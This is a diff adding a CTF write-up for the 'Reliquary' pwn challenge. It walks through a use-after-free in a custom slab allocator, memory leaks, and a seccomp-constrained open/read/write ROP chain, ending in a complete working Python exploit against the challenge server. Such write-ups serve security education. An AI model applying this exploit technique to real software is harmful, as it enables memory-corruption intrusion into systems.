@@ -1,0 +1,437 @@
+# Reliquary — CTF Pwn Writeup (150 pts)
+
+> **Flag:** `BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}`
+>
+> **Category:** Binary Exploitation (pwn) · **Author:** devjr
+> **Remote:** `nc 20.207.193.56 9101`
+> **Bug:** Use-After-Free in a custom slab allocator → arbitrary read/write → ROP (open/read/write) inside a seccomp sandbox.
+
+This writeup is written so that *you can follow along and reproduce every step*, even if you've only done a couple of heap challenges before. Every command and every line of the final exploit is here.
+
+---
+
+## 0. TL;DR (the whole attack in 8 lines)
+
+1. The program lets you **forge / inspect / reforge / discard** little "relics" (a classic heap note-taker).
+2. **discard() frees a relic but forgets to clear its table slot** → that's the Use-After-Free (UAF).
+3. The allocator is a tiny custom one living in the binary's own memory (BSS), so a freed chunk's leftover pointer **leaks the PIE base**.
+4. Re-allocating overlaps a freed *struct* with a freed *data buffer*, giving us a fake relic whose `size` and `data pointer` we fully control → **arbitrary read & write**.
+5. Read the GOT → **libc base**. Read libc's `environ` → **a stack address**.
+6. Find `main()`'s saved return address on the stack and overwrite it with a **ROP chain**.
+7. `execve` is blocked by **seccomp**, so we use **ORW**: `open("flag.txt")`, `read`, `write` the bytes to us.
+8. Gotcha: on the remote server `open()` returns **fd 6**, not 3. We make the chain figure out the fd by itself.
+
+---
+
+## 1. What you're given
+
+The archive `reliquary.tar.gz` contains:
+
+```
+reliquary                 # the challenge binary (64-bit ELF, PIE, stripped)
+libc.so.6                 # the exact libc the server uses (glibc 2.35, Ubuntu)
+ld-linux-x86-64.so.2      # the matching loader
+```
+
+Having the exact `libc` + `ld` is a gift: you can run the binary **locally with the same libc as the server**, so your offsets match.
+
+### Tools used
+- Linux (I used **WSL Ubuntu 24.04** on Windows). You need: `objdump`, `readelf`, `nm`, `gdb`, `python3`.
+- No pwntools required — the exploit uses plain Python `socket`. (pwntools makes this shorter if you have it; this writeup avoids it so there's nothing to install.)
+
+```bash
+# make them runnable
+chmod +x reliquary ld-linux-x86-64.so.2
+
+# run locally with the PROVIDED libc/loader (this is how the server runs it)
+./ld-linux-x86-64.so.2 --library-path . ./reliquary
+```
+
+---
+
+## 2. Recon — what are we dealing with?
+
+```bash
+file reliquary
+# ELF 64-bit LSB pie executable, x86-64, dynamically linked, stripped
+
+# protections (no checksec? just use readelf)
+readelf -d reliquary | grep -iE 'bind_now|flags'   # -> BIND_NOW  => Full RELRO
+readelf -lW reliquary | grep GNU_STACK              # -> RW (not RWX) => NX on
+readelf -r reliquary | grep stack_chk               # -> __stack_chk_fail => canary on
+```
+
+So: **Full RELRO, NX, Stack Canary, PIE.** Translation:
+- **Full RELRO** → can't overwrite the GOT. (We'll read it, not write it.)
+- **PIE** → addresses are randomized; we need a leak first.
+- **Canary** → can't do a naive stack buffer overflow; we'll need an *info leak* + a *write primitive*, not a blind smash.
+
+### The imports are the real tell
+
+```bash
+readelf -r reliquary | grep -iE 'seccomp|read|write|open|puts|alarm'
+```
+
+You'll see `seccomp_init`, `seccomp_rule_add`, `seccomp_load`. **Seccomp = syscall sandbox.** That's the signature of an **ORW challenge**: they block `execve` and expect you to open/read/write the flag file yourself.
+
+### Decode the seccomp filter
+
+Disassemble and read the `seccomp_rule_add` calls. Each one passes a syscall number in `edx` with action `0x7fff0000` (`SCMP_ACT_ALLOW`), and `seccomp_init(0)` sets the default to **KILL**.
+
+```bash
+objdump -d -Mintel reliquary | less   # look at the main function's seccomp section
+```
+
+Allowed syscalls (the numbers in `edx`):
+
+| num | syscall       | num   | syscall        |
+|-----|---------------|-------|----------------|
+| 0   | read          | 0xb   | munmap         |
+| 1   | write         | 0xc   | brk            |
+| 2   | open          | 0x3c  | exit           |
+| 0x101 (257) | openat | 0xe7 (231) | exit_group |
+| 3   | close         | 0xf   | rt_sigreturn   |
+| 8   | lseek         | 9     | mmap           |
+| 5   | fstat         | 0x106 (262) | newfstatat |
+
+**`execve` (59) and `execveat` are NOT here.** Confirmed: we must read the flag with open/read/write. This is **ORW**.
+
+---
+
+## 3. Reverse engineering the menu
+
+Run it and you get:
+
+```
+The Reliquary keeps what the world forgot.
+
+[1]forge [2]inspect [3]reforge [4]discard [5]leave
+>
+```
+
+Reading the disassembly, the five options are a textbook heap note-taker:
+
+| Menu          | What it does (in C-ish pseudocode)                                   |
+|---------------|---------------------------------------------------------------------|
+| **1 forge**   | `r = alloc(); r->size = n (1..0x30); r->data = alloc(); read(0, r->data, n); table[i] = r;` |
+| **2 inspect** | `write(1, table[i]->data, table[i]->size)`  ← our **read** primitive |
+| **3 reforge** | `read(0, table[i]->data, table[i]->size)`   ← our **write** primitive |
+| **4 discard** | frees `table[i]` and its data buffer …                               |
+| **5 leave**   | prints "the doors close." and **returns from main**                 |
+
+### The relic struct (48 bytes)
+
+```
+offset 0x00:  fd / next   (used by the free-list)
+offset 0x08:  size
+offset 0x10:  data pointer
+offset 0x18:  (unused)
+```
+
+### The custom allocator (this is the key)
+
+Instead of malloc, the program ships its **own tiny allocator** living entirely in the **binary's BSS**:
+
+- Chunks are a fixed **0x30 (48) bytes** each, carved from a static array starting at `binary_base + 0x40e0`.
+- So chunks are at `0x40e0`, `0x4110`, `0x4140`, … (call them `c0`, `c1`, `c2`, …).
+- There's a **LIFO free-list** head at `0x40c8`: freeing pushes a chunk; allocating pops it.
+
+Each "relic" uses **two** chunks: one for the 48-byte struct, one for the data buffer.
+
+Because the allocator is in the binary's own memory, **a freed chunk's `fd` pointer is a BSS address** — that's a free PIE leak later.
+
+---
+
+## 4. The bug: Use-After-Free
+
+Look closely at **discard (free)**. It pushes both the struct and its data buffer onto the free-list… **but it never sets `table[i] = NULL`.**
+
+```c
+// discard(i)  — simplified
+r = table[i];
+r->fd = freelist_head; freelist_head = r;        // push struct
+d = r->data;
+if (d) { d->fd = r; freelist_head = d; }          // push data buffer
+// BUG: table[i] still points at the freed struct r !
+```
+
+So after `discard(0)`, `table[0]` still points at the freed struct → **Use-After-Free**. We can still `inspect`/`reforge` a freed relic.
+
+---
+
+## 5. Building primitives
+
+### 5a. Leak the PIE base (the bootstrap)
+
+Do the minimum:
+
+```
+forge #0  (size 0x30)   -> struct = c0, data = c1
+discard #0              -> free-list: c1 -> c0 ; and free writes c1[0:8] = c0
+inspect #0              -> write(1, c0->data=c1, c0->size=0x30)
+```
+
+The last step prints the first bytes of `c1`, and free just wrote `c0` (a BSS pointer) there. So:
+
+```
+binary_base = leaked_c0 - 0x40e0
+```
+
+**PIE defeated.**
+
+### 5b. Overlap → arbitrary read/write
+
+Right after the discard, the free-list is `c1 -> c0`. The next `forge` pops **two** chunks:
+
+```
+forge #1 (size 0x30):
+    struct_B = pop() = c1
+    data_B   = pop() = c0      <-- data buffer lands ON TOP of the old struct c0 !
+    read(0, data_B=c0, 0x30)   <-- so whatever we type here becomes c0's bytes
+```
+
+But `table[0]` **still points at `c0`**. We now control `c0`'s bytes = we control the `size` and `data pointer` of relic #0. That gives us:
+
+- **Arbitrary read:** set `c0 = {size=N, data=ADDR}` then `inspect #0` → dumps N bytes at ADDR.
+- **Arbitrary write:** set `c0 = {size=N, data=ADDR}` then `reforge #0` → reads N bytes into ADDR.
+
+We rewrite `c0` each time by **reforge #1** (its data buffer *is* `c0`). Clean, reusable primitives.
+
+### 5c. Leak libc, then the stack
+
+- Arbitrary-read the GOT slot for `puts` (`binary_base + 0x3f88`) → a libc address → `libc_base = that - 0x80d70`.
+- Arbitrary-read libc's `environ` (`libc_base + 0x222200`) → a **stack address**.
+
+(Offsets come from the provided libc: `nm -D libc.so.6 | grep -wE 'puts|environ'`.)
+
+---
+
+## 6. Hijacking control flow (ROP)
+
+Full RELRO + no malloc hooks in glibc 2.35 → the cleanest target is the **return address of `main()` on the stack**. When you pick **leave (5)**, `main` executes `ret`, so if we overwrote that return address, our ROP chain runs.
+
+**Where is it?** `main` was called by `__libc_start_call_main` with a `call rax`; the instruction right after that call is the return address. Find it statically:
+
+```bash
+objdump -d -Mintel libc.so.6 | grep -A2 'call   rax'
+#   29d8e: call rax
+#   29d90: mov  edi,eax        <-- this (0x29d90) is main's saved return address
+#   29d92: call <exit>
+```
+
+So the value sitting in `main`'s return slot is `libc_base + 0x29d90`. We **dump a chunk of stack near `environ` and search for that exact value** to find the slot's address — robust, no hardcoded stack offsets.
+
+### ROP gadgets (from the provided libc)
+
+Find them by scanning the libc for byte patterns (`pop rdi;ret` = `5f c3`, etc.):
+
+```
+pop rdi ; ret          0x2a3e5
+pop rsi ; ret          0x2be51
+pop rdx ; pop rbx ; ret 0x90399   (no clean "pop rdx;ret" in 2.35, so use this)
+pop rax ; ret          0x45e40
+syscall ; ret          0x91206
+mov [rdx], rax ; ret   0x3a410    (used to move the fd — see §7)
+```
+
+### The ORW chain
+
+```
+open("flag.txt", 0, 0)        # rax = fd
+read(fd, buf, 0x200)          # buf = binary_base + 0x6000 (unused BSS, writable)
+write(1, buf, 0x200)          # send flag to us
+exit_group(0)
+```
+
+We write this chain over `main`'s return slot (and upward) with our arbitrary write, then choose **leave**.
+
+---
+
+## 7. The remote gotcha: `open()` does NOT return fd 3
+
+Locally everything worked. Remotely: nothing. Debugging showed the ROP *ran fine* (I confirmed by writing marker strings around each syscall) — the problem was `read`.
+
+On the server, the service is wrapped (socat/xinetd), which keeps file descriptors 3, 4, 5 busy. So `open("flag.txt")` returns **fd 6**, and `read(3, ...)` either reads nothing or **blocks on the socket forever**.
+
+I confirmed the exact fd with a probe chain: `open(path)` → `mov [rdx],rax` to store the returned fd into memory → `write(1, &fd, 8)`. Result: fd = **6** for files that exist, **-2 (ENOENT)** for files that don't (that's how I confirmed the flag is literally `flag.txt`).
+
+**The robust fix** — make the chain fd-agnostic. After `open`, `rax` holds the real fd. Use `mov [rdx], rax` to store `rax` straight into the stack slot that `read`'s `pop rdi ; ret` is about to pop. The chain patches itself at runtime, so it reads from whatever fd `open` actually returned (3 locally, 6 remotely — doesn't matter).
+
+One more reliability detail: the program does a **single `read()`** per input, so a big blob sent over the internet can arrive fragmented and get written partially. We dodge this by writing the ROP chain **8 bytes at a time** (each tiny `read()` gets its full 8 bytes).
+
+---
+
+## 8. Full exploit (plain Python, no pwntools)
+
+Save as `exploit.py`. Run remote: `python3 exploit.py remote`.
+Run locally (needs a `flag.txt` in some dir `D`): `python3 exploit.py D`.
+
+```python
+#!/usr/bin/env python3
+# Reliquary: custom-slab UAF -> arbitrary R/W -> leak PIE/libc/stack
+# -> overwrite main() return addr with a self-patching ORW ROP chain.
+import sys, socket, struct, time, subprocess
+
+HOST, PORT = "20.207.193.56", 9101
+
+# ---- libc 2.35 offsets (from the provided libc.so.6) ----
+OFF_PUTS, OFF_ENVIRON, OFF_RETMAIN = 0x80d70, 0x222200, 0x29d90
+G_POP_RDI, G_POP_RSI = 0x2a3e5, 0x2be51
+G_POP_RDX_RBX, G_POP_RAX, G_SYSCALL, G_MOV_RDX_RAX = 0x90399, 0x45e40, 0x91206, 0x3a410
+# ---- binary (PIE) relative ----
+GOT_PUTS, POOL0, BUF_BSS = 0x3f88, 0x40e0, 0x6000
+
+p64 = lambda x: struct.pack("<Q", x & (2**64-1))
+u64 = lambda b: struct.unpack("<Q", b.ljust(8, b"\0"))[0]
+
+class IO:
+    def __init__(self, mode):
+        self.buf = b""
+        if mode == "remote":
+            self.s = socket.create_connection((HOST, PORT), timeout=10); self.s.settimeout(2)
+            self.send = self.s.sendall
+            def _r(n):
+                try: return self.s.recv(n)
+                except socket.timeout: return b""
+            self._recv = _r
+        else:  # local: run under the provided loader+libc, cwd = `mode`
+            d = "."  # <-- set to the folder holding reliquary/libc/ld, or use absolute path
+            self.p = subprocess.Popen([f"{d}/ld-linux-x86-64.so.2","--library-path",d,f"{d}/reliquary"],
+                cwd=mode, stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.DEVNULL)
+            self.send = lambda b: (self.p.stdin.write(b), self.p.stdin.flush())
+            self._recv = lambda n: self.p.stdout.read1(n)
+    def recvn(self, n):
+        while len(self.buf) < n:
+            c = self._recv(4096)
+            if not c: break
+            self.buf += c
+        r, self.buf = self.buf[:n], self.buf[n:]; return r
+    def until(self, tok, t=10):
+        end = time.time()+t
+        while tok not in self.buf:
+            c = self._recv(4096)
+            if c: self.buf += c
+            elif time.time() > end: raise TimeoutError(repr(self.buf[-80:]))
+        i = self.buf.index(tok)+len(tok); r, self.buf = self.buf[:i], self.buf[i:]; return r
+
+# menu helpers
+def forge(io, size, data):
+    io.until(b"> "); io.send(b"1\n")
+    io.until(b"): "); io.send(str(size).encode()+b"\n")
+    io.until(b"bytes: "); io.send(data); io.until(b"forged relic")
+def inspect(io, idx, size):
+    io.until(b"> "); io.send(b"2\n")
+    io.until(b"which: "); io.send(str(idx).encode()+b"\n")
+    out = io.recvn(size); io.recvn(1); return out
+def reforge(io, idx, data):
+    io.until(b"> "); io.send(b"3\n")
+    io.until(b"which: "); io.send(str(idx).encode()+b"\n")
+    io.until(b"bytes: "); io.send(data); io.until(b"reforged")
+def discard(io, idx):
+    io.until(b"> "); io.send(b"4\n")
+    io.until(b"which: "); io.send(str(idx).encode()+b"\n"); io.until(b"discarded")
+def leave(io):
+    io.until(b"> "); io.send(b"5\n")
+
+def pwn(mode, filename=b"flag.txt"):
+    io = IO(mode); io.until(b"forgot.")
+
+    # (1-3) PIE leak via UAF: free leaves table[0] dangling; freed data buf holds a BSS ptr
+    forge(io, 0x30, b"A"*0x30)                 # struct=c0, data=c1
+    discard(io, 0)                             # free-list: c1 -> c0 ; writes c1[0:8]=c0
+    binbase = u64(inspect(io, 0, 0x30)[:8]) - POOL0
+    assert binbase & 0xfff == 0, "PIE leak failed"
+
+    # (4) overlap: forge reuses c1 as struct and c0 as data buffer; table[0] still = c0.
+    #     Set fake relic #0 {size=8, data=GOT_puts} and inspect -> libc leak.
+    forge(io, 0x30, (p64(0)+p64(8)+p64(binbase+GOT_PUTS)).ljust(0x30, b"\0"))
+    libc = u64(inspect(io, 0, 8)) - OFF_PUTS
+    assert libc & 0xfff == 0, "libc leak failed"
+
+    def set_fake(size, ptr): reforge(io, 1, (p64(0)+p64(size)+p64(ptr)).ljust(0x30, b"\0"))
+    def aread(addr, n): set_fake(n, addr); return inspect(io, 0, n)
+    def awrite8(addr, data):                   # write 8 bytes at a time (reliable over TCP)
+        for i in range(0, len(data), 8):
+            set_fake(len(data[i:i+8]), addr+i); reforge(io, 0, data[i:i+8])
+
+    # (5) stack leak + locate main()'s return slot by searching for libc+0x29d90
+    env = u64(aread(libc+OFF_ENVIRON, 8))
+    win = env - 0x400
+    dump = aread(win, 0x420)
+    idx = dump.find(p64(libc+OFF_RETMAIN))
+    assert idx != -1, "main ret addr not found"
+    ret_slot = win + idx
+
+    # (6) self-patching ORW chain: open() fd (rax) -> store into read()'s pop-rdi slot
+    buf = binbase + BUF_BSS; N = 0x200
+    g = []
+    g += [libc+G_POP_RDI, 0]            # [1] filename addr (patched below)
+    g += [libc+G_POP_RSI, 0]
+    g += [libc+G_POP_RDX_RBX, 0, 0]
+    g += [libc+G_POP_RAX, 2, libc+G_SYSCALL]           # open(fname,0,0) -> rax=fd
+    g += [libc+G_POP_RDX_RBX, 0, 0]     # [11] rdx = &read_fd_slot (patched below)
+    g += [libc+G_MOV_RDX_RAX]           # *read_fd_slot = fd
+    g += [libc+G_POP_RDI, 0]            # [15] fd placeholder (overwritten at runtime)
+    rd = len(g)-1
+    g += [libc+G_POP_RSI, buf]
+    g += [libc+G_POP_RDX_RBX, N, 0]
+    g += [libc+G_POP_RAX, 0, libc+G_SYSCALL]           # read(fd, buf, N)
+    g += [libc+G_POP_RDI, 1]
+    g += [libc+G_POP_RSI, buf]
+    g += [libc+G_POP_RDX_RBX, N, 0]
+    g += [libc+G_POP_RAX, 1, libc+G_SYSCALL]           # write(1, buf, N)
+    g += [libc+G_POP_RAX, 231, libc+G_POP_RDI, 0, libc+G_SYSCALL]  # exit_group(0)
+    g[1]  = ret_slot + len(g)*8         # filename lives right after the chain
+    g[11] = ret_slot + rd*8             # address of the read-fd slot
+    blob = b"".join(p64(x) for x in g) + filename + b"\0"
+    if len(blob) % 8: blob += b"\0"*(8-len(blob)%8)
+    awrite8(ret_slot, blob)
+
+    # (7) trigger: main returns into our chain
+    leave(io)
+    out = io.buf; io.buf = b""; end = time.time()+6
+    while time.time() < end:
+        c = io._recv(4096)
+        if c: out += c
+        else: time.sleep(0.05)
+        if b"}" in out: break
+    return out
+
+if __name__ == "__main__":
+    mode = sys.argv[1] if len(sys.argv) > 1 else "remote"
+    data = pwn(mode)
+    import re
+    m = re.search(rb"[A-Za-z0-9_]+\{[^}]*\}", data)
+    print("[+] FLAG:", m.group().decode() if m else "(not found)")
+    sys.stdout.buffer.write(b"[raw] " + data.strip(b"\x00") + b"\n")
+```
+
+---
+
+## 9. Run it
+
+```bash
+# against the server
+python3 exploit.py remote
+# [+] FLAG: BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}
+
+# local sanity test first (recommended):
+mkdir -p /tmp/t && echo 'flag{local_test}' > /tmp/t/flag.txt
+python3 exploit.py /tmp/t
+# [+] FLAG: flag{local_test}
+```
+
+> Note: in local mode, set the loader folder `d` in the `IO` class to the directory that contains `reliquary`, `libc.so.6`, `ld-linux-x86-64.so.2` (absolute path is easiest).
+
+---
+
+## 10. Lessons / takeaways
+
+- **Imports tell the story.** Seeing `seccomp_*` immediately = "this is ORW, build open/read/write."
+- **A custom allocator in BSS is a double gift:** its pointers leak the PIE base, and overlapping chunks give arbitrary R/W with no libc-heap mechanics.
+- **The UAF root cause** was one missing line: `table[i] = NULL` after free.
+- **Find the return address by value, not by a hardcoded offset.** Dump stack near `environ`, search for `libc_base + 0x29d90`. Immune to differing environments.
+- **Never assume `open()` returns fd 3 on remote.** Socket wrappers hold low fds; let the chain capture `rax` and reuse it (`mov [rdx], rax` into read's fd slot).
+- **One `read()` per input = fragmentation risk.** Writing 8 bytes at a time makes it rock-solid over the network.
+
+Flag: `BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}`
